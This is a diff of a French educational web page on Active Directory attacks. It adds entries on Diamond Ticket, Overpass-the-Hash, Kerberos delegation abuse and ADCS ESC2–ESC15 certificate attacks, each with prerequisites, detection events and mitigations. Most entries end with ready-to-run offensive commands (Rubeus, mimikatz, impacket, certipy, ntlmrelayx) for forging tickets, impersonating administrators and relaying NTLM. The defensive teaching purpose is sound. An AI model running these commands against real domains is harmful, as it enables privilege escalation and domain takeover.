@@ -239,7 +239,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
     <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-diamond-ticket" aria-controls="ad-p-diamond-ticket" aria-selected="false" tabindex="-1" data-chemin="kerberos/forges/diamond-ticket" data-panneau="diamond-ticket">Diamond Ticket</button>
   </div>
   <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Hash vers ticket" data-parent="kerberos/conversion">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-overpass-the-hash" aria-controls="ad-p-overpass-the-hash" aria-selected="false" tabindex="-1" data-chemin="kerberos/conversion/overpass-the-hash" data-panneau="overpass-the-hash">Overpass-the-Hash</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-overpass-the-hash" aria-controls="ad-p-overpass-the-hash" aria-selected="false" tabindex="-1" data-chemin="kerberos/conversion/overpass-the-hash" data-panneau="overpass-the-hash">Overpass-the-Hash (Pass-the-Key)</button>
   </div>
   <div class="ad-barre ad-barre--sous" role="tablist" aria-label="Sous-familles de Délégations" data-parent="delegations">
     <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="delegations/s4u">Délégation contrainte (S4U)</button>
@@ -362,7 +362,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
     <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/maj">Mises à jour</button>
   </div>
   <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : SCCM / MECM" data-parent="ecosysteme/sccm">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sccm-pxe" aria-controls="ad-p-sccm-pxe" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sccm/sccm-pxe" data-panneau="sccm-pxe">PXE — secrets dans les images</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sccm-pxe" aria-controls="ad-p-sccm-pxe" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sccm/sccm-pxe" data-panneau="sccm-pxe">PXE : secrets dans les images</button>
     <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sccm-client-push" aria-controls="ad-p-sccm-client-push" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sccm/sccm-client-push" data-panneau="sccm-client-push">Client push install</button>
     <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sccm-naa" aria-controls="ad-p-sccm-naa" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sccm/sccm-naa" data-panneau="sccm-naa">NAA et secrets de stratégie</button>
   </div>
@@ -370,7 +370,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
     <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sauvegardes-ntds" aria-controls="ad-p-sauvegardes-ntds" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sauvegardes/sauvegardes-ntds" data-panneau="sauvegardes-ntds">Restaurer la base AD</button>
   </div>
   <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Bases de données" data-parent="ecosysteme/bdd">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-mssql-liens" aria-controls="ad-p-mssql-liens" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/bdd/mssql-liens" data-panneau="mssql-liens">MSSQL — liens de confiance</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-mssql-liens" aria-controls="ad-p-mssql-liens" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/bdd/mssql-liens" data-panneau="mssql-liens">MSSQL : liens de confiance</button>
   </div>
   <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Mises à jour" data-parent="ecosysteme/maj">
     <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-wsus" aria-controls="ad-p-wsus" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/maj/wsus" data-panneau="wsus">WSUS</button>
@@ -526,11 +526,47 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-diamond-ticket" aria-labelledby="ad-t-diamond-ticket" data-panneau="diamond-ticket">
       <h2>Diamond Ticket</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Pas un ticket fabriqué de toutes pièces : on demande au KDC un TGT parfaitement légitime pour notre compte, on le déchiffre avec la clé AES de <code>krbtgt</code>, on réécrit le PAC, et on le scelle de nouveau. Presque tout le ticket reste vrai — c&rsquo;est ce qui le rend discret.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/diamond-ticket.html" title="Diamond Ticket — un vrai TGT au PAC réécrit" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/diamond-ticket.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Contrairement au Golden Ticket, la demande initiale (4768) existe, les durées sont cohérentes et le ticket vient du KDC : il échappe à la détection « 4769 sans 4768 ».</div>
+      <div class="ad-point"><strong>Prérequis</strong> : la clé <strong>AES</strong> de <code>krbtgt</code> (le RC4 ne suffit pas : le PAC est signé avec les clés du KDC), et les identifiants de son propre compte.</div>
+      <div class="ad-point"><strong>Butin</strong> : un TGT pour n&rsquo;importe qui, avec les groupes qu&rsquo;on veut.</div>
+      <div class="ad-point">Variante <strong>Sapphire Ticket</strong> : on remplace seulement certains éléments du PAC par ceux du vrai ticket, pour brouiller encore plus la détection.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Comparaison du PAC des tickets avec l&rsquo;annuaire réel : groupes ou durées incohérents.</div>
+      <div class="ad-point">Détections comportementales (Defender for Identity) plutôt que par événements.</div>
+      <div class="ad-point"><strong>Parade</strong> : réinitialiser <code>krbtgt</code> deux fois — comme toujours après un vol de clé.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>Rubeus diamond /aes256:&lt;clé krbtgt&gt; /user:utilisateur /password:motdepasse /createnetonly:1</code></div>
+      <div class="ad-point">Sapphire : <code>Rubeus sapphire</code> (même principe, PAC partiellement réécrit).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-overpass-the-hash" aria-labelledby="ad-t-overpass-the-hash" data-panneau="overpass-the-hash">
-      <h2>Overpass-the-Hash</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <h2>Overpass-the-Hash (Pass-the-Key)</h2>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Avec le hash NTLM d&rsquo;un compte, on fabrique soi-même la pré-authentification Kerberos et on obtient un vrai TGT. Le hash NTLM est littéralement la clé Kerberos RC4 du compte : le KDC ne voit pas la différence.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/overpass-the-hash.html" title="Overpass-the-Hash — le hash devient un ticket" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/overpass-the-hash.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Pour un compte autorisé à RC4, le hash NTLM <strong>est</strong> la clé Kerberos. Le KDC ne peut pas distinguer un client qui connaît son mot de passe d&rsquo;un client qui connaît son hash.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : le hash NTLM (Pass-the-Key : la clé AES 256, qui marche aussi sur les comptes « AES only »).</div>
+      <div class="ad-point"><strong>Butin</strong> : un TGT — donc tout ce que Kerberos offre : délégations, S4U, tickets transitables.</div>
+      <div class="ad-point">La différence avec <strong>Pass-the-Hash</strong> : NTLM reste limité (signatures, pas de délégation) ; ici on obtient du Kerberos.</div>
+      <div class="ad-point">Et avec <strong>Pass-the-Ticket</strong> : là, on réutilise un ticket volé ; ici on fabrique un ticket neuf depuis un hash.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4768</strong> avec <code>etype</code> 0x17 (RC4) pour un compte qui possède une clé AES : signature d&rsquo;un outil qui ne connaît que le hash.</div>
+      <div class="ad-point">Aucun <strong>4776</strong> (validation NTLM) juste avant : la session n&rsquo;est jamais passée par NTLM.</div>
+      <div class="ad-point"><strong>Parade</strong> : désactiver RC4, Credential Guard, comptes « Protected Users ».</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>Rubeus asktgt /user:utilisateur /rc4:&lt;hash&gt; /ptt</code></div>
+      <div class="ad-point"><code>impacket-getTGT domaine.lab/utilisateur -hashes :&lt;hash&gt;</code></div>
+      <div class="ad-point">mimikatz <code>sekurlsa::pth /user:utilisateur /rc4:&lt;hash&gt; /domain:domaine.lab</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-rbcd" aria-labelledby="ad-t-rbcd" data-panneau="rbcd">
       <h2>RBCD</h2>
@@ -557,15 +593,74 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-delegation-contrainte" aria-labelledby="ad-t-delegation-contrainte" data-panneau="delegation-contrainte">
       <h2>Délégation contrainte classique</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un compte de service est autorisé par l&rsquo;administrateur à agir au nom des utilisateurs vers une liste de services. En compromettant ce compte, on obtient un ticket d&rsquo;administrateur pour chacun de ces services — sans jamais connaître un mot de passe.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/delegation-contrainte.html" title="Délégation contrainte — la liste du compte qui délègue" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/delegation-contrainte.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Dans la délégation contrainte, c&rsquo;est l&rsquo;administrateur qui a configuré, sur le compte de service, la liste des services vers lesquels il peut déléguer. Le KDC fait confiance à cette liste — et à quiconque contrôle le compte.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : le mot de passe ou la clé d&rsquo;un compte avec <code>msDS-AllowedToDelegateTo</code> non vide.</div>
+      <div class="ad-point"><strong>Butin</strong> : un ticket pour les services listés seulement — <code>cifs</code>, <code>ldap</code>, <code>http</code> sur la cible.</div>
+      <div class="ad-point">Avec <code>TrustedToAuthForDelegation</code> (transition de protocole), S4U2Self marche sans TGT de l&rsquo;utilisateur : sinon, il faut un ticket interactif en plus.</div>
+      <h3>La différence avec le RBCD</h3>
+      <div class="ad-point">Délégation contrainte : la liste est portée par le <strong>compte qui délègue</strong> — config par l&rsquo;admin.</div>
+      <div class="ad-point">RBCD : la liste est portée par la <strong>cible</strong> — écrite par quiconque a un droit d&rsquo;écriture dessus.</div>
+      <div class="ad-point">Le vecteur d&rsquo;entrée change, mais la mécanique S4U2Self + S4U2Proxy est identique.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4769</strong> avec les options S4U (<code>0x40810000</code>) pour un ticket vers une cible, au nom d&rsquo;un utilisateur qui ne s&rsquo;y connecte jamais.</div>
+      <div class="ad-point">Énumération régulière des comptes délégataires (<code>findDelegation</code>).</div>
+      <div class="ad-point"><strong>Parade</strong> : comptes gMSA, retirer les délégations inutiles, marquer les comptes sensibles <code>NOT_DELEGATED</code>.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>impacket-findDelegation domaine.lab/utilisateur:motdepasse</code> — liste les délégations</div>
+      <div class="ad-point"><code>impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur domaine/svc-web -hashes :&lt;hash&gt;</code></div>
+      <div class="ad-point">Rubeus <code>s4u /user:svc-web /rc4:&lt;hash&gt; /impersonateuser:administrateur /msdsspn:cifs/srv01</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-s4u2self" aria-labelledby="ad-t-s4u2self" data-panneau="s4u2self">
       <h2>S4U2Self</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Tout compte qui porte un SPN peut demander au KDC un ticket « pour n&rsquo;importe quel utilisateur, vers lui-même ». Avec la clé du compte machine d&rsquo;un serveur, on obtient un ticket d&rsquo;administrateur pour ce serveur — sans toucher au domaine.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/s4u2self.html" title="S4U2Self — un ticket pour moi, au nom de n&#39;importe qui" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/s4u2self.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">S4U est un service qui agit au nom d&rsquo;un utilisateur : il faut donc être un service, et un compte machine l&rsquo;est. Le KDC délivre le ticket sans vérifier que l&rsquo;utilisateur est au courant.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : la clé (mot de passe, hash ou AES) d&rsquo;un compte qui porte un SPN — un compte machine en a un par défaut.</div>
+      <div class="ad-point"><strong>Butin</strong> : un accès administrateur à la machine du compte utilisé — et seulement elle.</div>
+      <div class="ad-point">Sans <code>altservice</code>, le ticket n&rsquo;est pas transmissible (<code>forwardable</code>) : il sert sur la machine elle-même.</div>
+      <h3>La variante utile</h3>
+      <div class="ad-point">Avec Rubeus <code>/altservice:cifs,http</code>, le même mécanisme produit des tickets pour plusieurs SPN de la cible.</div>
+      <div class="ad-point">Combinée au <strong>RBCD</strong>, c&rsquo;est exactement l&rsquo;étape finale de l&rsquo;attaque — voir les fiches RBCD et délégation contrainte.</div>
+      <div class="ad-point">Depuis fin 2022, le KDC refuse S4U2Self pour les comptes marqués « sensibles » (et les Protected Users).</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4769</strong> S4U2Self : nom d&rsquo;utilisateur demandé différent du compte demandeur, souvent avec <code>etype</code> 0x12 (AES).</div>
+      <div class="ad-point"><strong>Parade</strong> : marquer sensibles les comptes qui n&rsquo;ont pas besoin de délégation, surveiller les 4769 S4U.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>Rubeus s4u /self /impersonateuser:administrateur /altservice:cifs/srv01 /rc4:&lt;hash&gt;</code></div>
+      <div class="ad-point"><code>impacket-getST -self -impersonate administrateur -spn cifs/srv01.domaine.lab domaine/srv01 -hashes :&lt;hash&gt;</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-delegation-non-contrainte" aria-labelledby="ad-t-delegation-non-contrainte" data-panneau="delegation-non-contrainte">
       <h2>Délégation non contrainte</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un serveur en délégation non contrainte conserve en clair, dans LSASS, le TGT de quiconque s&rsquo;authentifie chez lui en Kerberos. On y récolte les TGT de tous — et avec PrinterBug, celui du contrôleur de domaine lui-même.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/delegation-non-contrainte.html" title="Délégation non contrainte — les TGT qui s&#39;empilent" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/delegation-non-contrainte.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Pour permettre la redélégation, le protocole joint le TGT du client à la demande. Le serveur le conserve en clair dans LSASS : c&rsquo;est par conception.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : administrateur d&rsquo;un serveur configuré <code>TrustedForDelegation</code> (sans liste).</div>
+      <div class="ad-point"><strong>Butin</strong> : les TGT de tout utilisateur qui passe — et avec PrinterBug, celui du <strong>DC</strong> : DCSync direct.</div>
+      <div class="ad-point">Classique : les serveurs Exchange, SQL ou web d&rsquo;anciennes archi sont en délégation non contrainte.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4624</strong> de type 3 depuis le compte machine du DC vers un hôte non-DC : haute fidélité.</div>
+      <div class="ad-point"><strong>4768</strong> / <strong>4769</strong> pour des tickets de DC$ vers des hôtes inattendus.</div>
+      <div class="ad-point"><strong>Parade</strong> : retirer la case, traiter ces serveurs comme Tier 0, comptes privilégiés « sensibles » / Protected Users, spooler coupé sur les DC.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>Rubeus monitor /interval:5 /filteruser:DC$</code> — capture les TGT entrants</div>
+      <div class="ad-point"><code>SpoolSample</code> / <code>printerbug.py</code> pour la coercition</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc1" aria-labelledby="ad-t-esc1" data-panneau="esc1">
       <h2>ESC1</h2>
@@ -596,67 +691,335 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc2-esc3" aria-labelledby="ad-t-esc2-esc3" data-panneau="esc2-esc3">
       <h2>ESC2 &amp; ESC3</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">ESC2 : un modèle à l&rsquo;EKU « Any Purpose » ou sans EKU sert à tout, dont l&rsquo;authentification client. ESC3 : un modèle à l&rsquo;EKU « Certificate Request Agent » permet de demander des certificats au nom d&rsquo;autres personnes. Deux routes vers le même certificat admin.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/esc2-esc3.html" title="ESC2 &amp; ESC3 — des EKU trop larges" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/esc2-esc3.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">L&rsquo;EKU d&rsquo;un certificat est le seul garde-fou du KDC sur son usage. Trop large — ou absent — il n&rsquo;interdit rien.</div>
+      <div class="ad-point"><strong>ESC2</strong> : EKU « Any Purpose » ou aucun — le certificat sert en client, en serveur, partout.</div>
+      <div class="ad-point"><strong>ESC3 (scénario 1)</strong> : EKU « Certificate Request Agent » accessible → certificats pour autrui.</div>
+      <div class="ad-point"><strong>ESC3 (scénario 2)</strong> : le modèle autorise l&rsquo;inscription par un agent — à combiner avec un agent qu&rsquo;on contrôle.</div>
+      <div class="ad-point"><strong>Prérequis commun</strong> : le droit d&rsquo;inscription sur le modèle, pour un compte ordinaire.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Audit des modèles : <code>certipy find -vulnerable</code>, Locksmith.</div>
+      <div class="ad-point"><strong>4886</strong> / <strong>4887</strong> avec l&rsquo;EKU agent pour des demandes hors processus légitime.</div>
+      <div class="ad-point"><strong>Parade</strong> : un EKU précis par modèle, approbation obligatoire, droits resserrés.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template ModeleAgent</code> puis demande pour l&rsquo;admin</div>
+      <div class="ad-point"><code>certipy auth -pfx admin.pfx</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc4" aria-labelledby="ad-t-esc4" data-panneau="esc4">
       <h2>ESC4</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">On n&rsquo;a aucun droit d&rsquo;inscription spécial, mais un droit d&rsquo;écriture sur l&rsquo;objet « modèle ». On rend le modèle vulnérable (ESC1), on demande le certificat, puis on restaure le modèle : une modification temporaire, jamais visible après coup.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/esc4.html" title="ESC4 — réécrire le modèle de certificat" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/esc4.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Un modèle de certificat est un objet Active Directory comme un autre : <code>GenericWrite</code>, <code>GenericAll</code>, <code>WriteOwner</code> ou <code>WriteDACL</code> dessus s&rsquo;obtiennent par les mêmes chemins que partout ailleurs.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : un droit d&rsquo;écriture sur l&rsquo;objet <code>pKICertificateTemplate</code>.</div>
+      <div class="ad-point"><strong>Butin</strong> : un certificat au nom de n&rsquo;importe qui — la recette ESC1.</div>
+      <div class="ad-point">Après restauration, les outils d&rsquo;audit ne voient <strong>pas</strong> de modèle vulnérable : l&rsquo;événement 5136 pendant la fenêtre reste le seul indice.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5136</strong> sur un objet de classe <code>pKICertificateTemplate</code> — notamment sur <code>msPKI-Certificate-Name-Flag</code>.</div>
+      <div class="ad-point"><strong>4886</strong> / <strong>4887</strong> sur la CA juste après la modification.</div>
+      <div class="ad-point"><strong>Parade</strong> : droits d&rsquo;administration des modèles réservés au Tier 0 PKI.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>certipy template -ca REDFISH-CA -template ModeleVulnerable -write-default-configuration</code> — puis retour à la config d&rsquo;origine</div>
+      <div class="ad-point"><code>certipy req</code> et <code>certipy auth</code> comme en ESC1</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc6" aria-labelledby="ad-t-esc6" data-panneau="esc6">
       <h2>ESC6</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Si la CA a le drapeau EDITF_ATTRIBUTESUBJECTALTNAME2, elle accepte un SAN fourni par l&rsquo;inscrit dans n&rsquo;importe quelle demande, quel que soit le modèle. L&rsquo;effet d&rsquo;ESC1 — mais sur tous les modèles d&rsquo;un coup.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/esc6.html" title="ESC6 — le SAN libre pour tous les modèles" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/esc6.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">C&rsquo;est un réglage global de la CA, hérité de Windows 2000 pour la compatibilité des périphériques réseau. Aucun modèle ne peut le compenser.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : le drapeau actif sur la CA, et le droit d&rsquo;inscription sur n&rsquo;importe quel modèle client.</div>
+      <div class="ad-point"><strong>Butin</strong> : un certificat au nom de n&rsquo;importe qui — la recette ESC1, sans modèle vulnérable.</div>
+      <div class="ad-point">À noter : depuis les mises à jour de mai 2022, le KDC se fie d&rsquo;abord au SID du certificat — ESC6 ne passe alors que si la correspondance forte n&rsquo;est pas appliquée, ou par Schannel.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><code>certipy find</code> signale le drapeau ; <code>certutil -getreg policy\EditFlags</code> côté CA.</div>
+      <div class="ad-point"><strong>Parade</strong> : retirer le drapeau (<code>certutil -setreg policy\EditFlags -EDITF_ATTRIBUTESUBJECTALTNAME2</code>) et redémarrer le service.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template Utilisateur -upn administrateur</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc15" aria-labelledby="ad-t-esc15" data-panneau="esc15">
       <h2>ESC15</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Les modèles « Schema Version 1 », hérités de Windows 2000, ne contrôlent pas les stratégies d&rsquo;application envoyées dans la demande : on injecte l&rsquo;EKU de son choix dans la CSR — Client Authentication, ou agent d&rsquo;inscription. CVE-2024-49019.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/esc15.html" title="ESC15 — l&#39;EKU injecté dans la demande" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/esc15.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Les modèles v1 ignorent les protections ajoutées aux versions 2 et 3 : ils n&rsquo;imposent pas la liste des stratégies d&rsquo;application — l&rsquo;EKU — et laissent passer celle de la demande.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : droit d&rsquo;inscription sur un modèle Schema Version 1 ; deux variantes — injecter Client Authentication (avec SAN libre, comme ESC1) ou Certificate Request Agent (puis enrollment pour autrui, comme ESC3).</div>
+      <div class="ad-point"><strong>Butin</strong> : un certificat au nom de l&rsquo;administrateur.</div>
+      <div class="ad-point">Corrigé en <strong>novembre 2024</strong> (CVE-2024-49019) : la CA rejette désormais les stratégies envoyées dans la demande.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Lister les modèles avec <code>msPKI-Template-Schema-Version</code> à 1 et leurs droits d&rsquo;inscription.</div>
+      <div class="ad-point"><strong>4886</strong> / <strong>4887</strong> avec des stratégies d&rsquo;application inhabituelles.</div>
+      <div class="ad-point"><strong>Parade</strong> : patcher la CA, supprimer les modèles v1 inutilisés, resserrer les droits.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template WebServer -upn administrateur -application-policies 'Client Authentication'</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc8" aria-labelledby="ad-t-esc8" data-panneau="esc8">
       <h2>ESC8</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">L&rsquo;interface web d&rsquo;inscription de la CA accepte l&rsquo;authentification NTLM. On force une machine à s&rsquo;authentifier chez nous et on relaie sa négociation vers cette interface : elle délivre un certificat au nom de la victime.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/esc8.html" title="ESC8 — relais NTLM jusqu&#39;au certificat" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/esc8.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Côté CA, l&rsquo;HTTP d&rsquo;inscription sans TLS obligatoire ni protection étendue (EPA) : le relais NTLM fonctionne comme vers n&rsquo;importe quel service HTTP.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : une victime coercable, un endpoint d&rsquo;inscription HTTP accessible (<code>/certsrv</code>).</div>
+      <div class="ad-point"><strong>Butin</strong> : le certificat de la machine ou de l&rsquo;utilisateur relayé — donc son identité, et souvent son hash via Pass-the-Certificate.</div>
+      <div class="ad-point">Le certificat obtenu s&rsquo;utilise comme en Pass-the-Certificate : PKINIT, ou Schannel.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4886</strong> / <strong>4887</strong> sur la CA : émission pour un compte issu d&rsquo;un hôte inattendu.</div>
+      <div class="ad-point"><strong>4776</strong> (validation NTLM) sur la CA.</div>
+      <div class="ad-point"><strong>Parade</strong> : imposer HTTPS et protection étendue sur <code>/certsrv</code>, signer SMB et LDAP.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>ntlmrelayx.py -t http://ca.domaine.lab/certsrv/certfnsh.asp --adcs --smb-server-port 445</code></div>
+      <div class="ad-point"><code>certipy relay -target http://ca.domaine.lab</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc11" aria-labelledby="ad-t-esc11" data-panneau="esc11">
       <h2>ESC11</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Même relais NTLM qu&rsquo;ESC8, mais vers l&rsquo;interface RPC d&rsquo;inscription de la CA (ICPR), lorsque la signature RPC n&rsquo;est pas exigée. Résultat identique : un certificat au nom de la machine relayée.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/esc11.html" title="ESC11 — relais NTLM vers l&#39;enrollment RPC" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/esc11.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le endpoint RPC d&rsquo;inscription n&rsquo;impose pas d&rsquo;intégrité : l&rsquo;authentification relaisée est acceptée telle quelle.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : une victime coercable, et la CA sans exigence de signature RPC.</div>
+      <div class="ad-point"><strong>Butin</strong> : le certificat de la victime — identique à ESC8 en résultat.</div>
+      <div class="ad-point">ESC8 passe par HTTP, ESC11 par RPC : seul le protocole d&rsquo;inscription change.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Mêmes signaux qu&rsquo;ESC8 : <strong>4886</strong> / <strong>4887</strong> pour un compte issu d&rsquo;un hôte inattendu, avec du trafic RPC d&rsquo;inscription.</div>
+      <div class="ad-point"><strong>Parade</strong> : imposer la signature RPC d&rsquo;inscription sur la CA.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>ntlmrelayx.py -t rpc://ca.domaine.lab -rpc-mode ICPR -icpr-ca-name REDFISH-CA</code></div>
